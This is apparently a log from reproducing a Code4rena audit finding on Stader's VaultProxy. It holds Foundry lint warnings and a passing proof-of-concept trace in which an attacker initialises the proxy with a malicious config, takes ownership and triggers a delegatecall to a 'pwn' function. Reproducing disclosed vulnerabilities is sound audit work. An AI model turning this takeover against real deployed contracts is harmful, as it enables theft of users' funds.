@@ -1,0 +1,134 @@
+### ac_code4rena__2023-06-stader__H1 start 2026-12-03T14:51:46+00:00
+1136 │ ┏                     abi.encodePacked(
+1137 │ ┃                         "AccessControl: account ",
+1138 │ ┃                         StringsUpgradeable.toHexString(account),
+1139 │ ┃                         " is missing role ",
+1140 │ ┃                         StringsUpgradeable.toHexString(uint256(role), 32)
+1141 │ ┃                     )
+     │ ┗━━━━━━━━━━━━━━━━━━━━━┛
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/encode-packed-collision
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1793:75
+     │
+1793 │           (, bytes memory pubkey, , , address withdrawVaultAddress, , , ) = INodeRegistry(nodeRegistry).validatorRegistry(
+     │ ┏━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┛
+1794 │ ┃             _validatorId
+1795 │ ┃         );
+     │ ┗━━━━━━━━━┛
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1809:74
+     │
+1809 │           (, , , , address withdrawVaultAddress, uint256 operatorId, , ) = INodeRegistry(nodeRegistry).validatorRegistry(
+     │ ┏━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┛
+1810 │ ┃             _validatorId
+1811 │ ┃         );
+     │ ┗━━━━━━━━━┛
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1815:38
+     │
+1815 │         (, , , , address operator) = INodeRegistry(nodeRegistry).operatorStructById(operatorId);
+     │                                      ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1826:56
+     │
+1826 │         (, , , , address withdrawVaultAddress, , , ) = INodeRegistry(nodeRegistry).validatorRegistry(_validatorId);
+     │                                                        ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1838:46
+     │
+1838 │         (, , , , , uint256 operatorId, , ) = INodeRegistry(nodeRegistry).validatorRegistry(_validatorId);
+     │                                              ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1839:45
+     │
+1839 │         (, , , , address operatorAddress) = INodeRegistry(nodeRegistry).operatorStructById(operatorId);
+     │                                             ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1850:45
+     │
+1850 │         (, , , , address operatorAddress) = INodeRegistry(nodeRegistry).operatorStructById(_operatorId);
+     │                                             ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+warning[unused-return]: return value of an external call is not used
+     ╭▸ contracts/code4rena/2023-06-stader/H1_VaultProxy/StaderConfig.sol:1888:56
+     │
+1888 │         (, , , , address withdrawVaultAddress, , , ) = INodeRegistry(nodeRegistry).validatorRegistry(validatorId);
+     │                                                        ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/unused-return
+
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_code4rena__2023-06-stader__H1/VaultProxy_poc.t.sol:VaultProxy_poc
+[PASS] test_initialise_hijacksOwnerAndDelegatecall() (gas: 228598)
+Traces:
+  [228598] VaultProxy_poc::test_initialise_hijacksOwnerAndDelegatecall()
+    ├─ [2381] VaultProxy::owner() [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000
+    ├─ [0] VM::assertEq(0x0000000000000000000000000000000000000000, 0x0000000000000000000000000000000000000000) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2333] VaultProxy::isInitialized() [staticcall]
+    │   └─ ← [Return] false
+    ├─ [0] VM::assertFalse(false) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::startPrank(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e])
+    │   └─ ← [Return]
+    ├─ [116364] VaultProxy::initialise(true, 1, 1, MaliciousStaderConfig: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a])
+    │   ├─ [2319] MaliciousStaderConfig::getAdmin() [staticcall]
+    │   │   └─ ← [Return] attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]
+    │   └─ ← [Stop]
+    ├─ [39021] VaultProxy::fallback(999)
+    │   ├─ [2286] MaliciousStaderConfig::getValidatorWithdrawalVaultImplementation() [staticcall]
+    │   │   └─ ← [Return] MaliciousImpl: [0x2e234DAe75C793f67A35089C9d99245E1C58470b]
+    │   ├─ [5190] MaliciousImpl::pwn(999) [delegatecall]
+    │   │   └─ ← [Stop]
+    │   └─ ← [Return]
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    ├─ [2333] VaultProxy::isInitialized() [staticcall]
+    │   └─ ← [Return] true
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2381] VaultProxy::owner() [staticcall]
+    │   └─ ← [Return] attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]
+    ├─ [0] VM::assertEq(attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e], attacker: [0x9dF0C6b0066D5317aA5b38B36850548DaCCa6B4e]) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2404] VaultProxy::staderConfig() [staticcall]
+    │   └─ ← [Return] MaliciousStaderConfig: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a]
+    ├─ [0] VM::assertEq(MaliciousStaderConfig: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a], MaliciousStaderConfig: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a]) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2383] VaultProxy::id() [staticcall]
+    │   └─ ← [Return] 999
+    ├─ [0] VM::assertEq(999, 999) [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 967.50µs (221.51µs CPU time)
+
+Ran 1 test suite in 8.30ms (967.50µs CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
